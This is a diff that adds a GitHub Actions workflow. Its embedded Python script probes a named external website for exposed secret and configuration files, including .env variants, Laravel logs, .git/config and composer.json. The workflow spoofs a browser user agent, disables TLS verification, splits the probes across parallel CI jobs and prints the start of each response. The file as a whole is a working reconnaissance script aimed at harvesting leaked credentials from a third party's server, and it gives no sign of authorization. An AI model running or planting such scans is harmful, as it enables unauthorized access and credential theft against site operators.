@@ -1,0 +1,27 @@
+name: kilo14
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [a, b, c]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          U=['/.env', '/.env.txt', '/%2eenv', '/.EnV', '//env', '/env', '/public/.env', '/storage/', '/storage/images/', '/storage/logs/laravel.log', '/storage/logs/', '/.user.ini', '/composer.json', '/.git/config', '/index.php', '/favicon.ico']
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          chunk=[U[0:6],U[6:11],U[11:16]][ 'abc'.index(V) ]
+          for u in chunk:
+              try:
+                  r=s.get(B+u, timeout=15, verify=False, allow_redirects=False)
+                  print(u, r.status_code, len(r.content), repr(r.text[:110].replace('\n',' ')), flush=True)
+              except Exception as e: print(u, 'ERR', type(e).__name__, flush=True)
+          PY
